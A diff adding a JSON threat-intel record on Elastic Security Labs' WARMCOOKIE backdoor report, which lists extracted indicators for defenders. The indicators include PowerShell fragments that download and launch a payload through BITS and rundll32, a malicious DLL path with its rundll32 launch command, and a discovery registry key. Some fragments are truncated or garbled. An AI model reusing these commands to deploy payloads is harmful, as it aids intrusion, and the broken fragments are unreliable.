@@ -1,0 +1,58 @@
+{
+ "id": "2024-06-12-elastic-labs-dipping-into-danger-the-warmcookie-backdoor",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Dipping into Danger: The WARMCOOKIE backdoor",
+ "url": "https://www.elastic.co/security-labs/threat-command/dipping-into-danger",
+ "published": "2024-06-12",
+ "summary": "Elastic Security Labs observed threat actors masquerading as recruiting firms to deploy a new malware backdoor called WARMCOOKIE. This malware has standard backdoor capabilities, including capturing screenshots, executing additional malware, and reading/writing files.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Elastic Security has created YARA rules to identify this activity. Below are YARA rules to identify WARMCOOKIE",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "[System.IO.Path]::GetRandomFileName(); Start-BitsTransfer -Source",
+   "section": "REF6127 campaign overview"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "',Start'; rundll32.exe $p; Start-Sleep -Seconds 10} -Argument 0 | wait-job | Receive-Job",
+   "section": "REF6127 campaign overview"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\RtlUpd\\RtlUpd.dll",
+   "section": "Stage 1"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\WINDOWS\\system32\\rundll32.exe\" \"C:\\ProgramData\\RtlUpd\\RtlUpd.dll\",Start /p",
+   "program": "rundll32.exe",
+   "section": "Stage 1"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall",
+   "section": "Retrieve installed programs - command ID (3)"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /cwithout",
+   "program": "cmd.exe",
+   "section": "Command-line execution - command ID (4)"
+  }
+ ]
+}
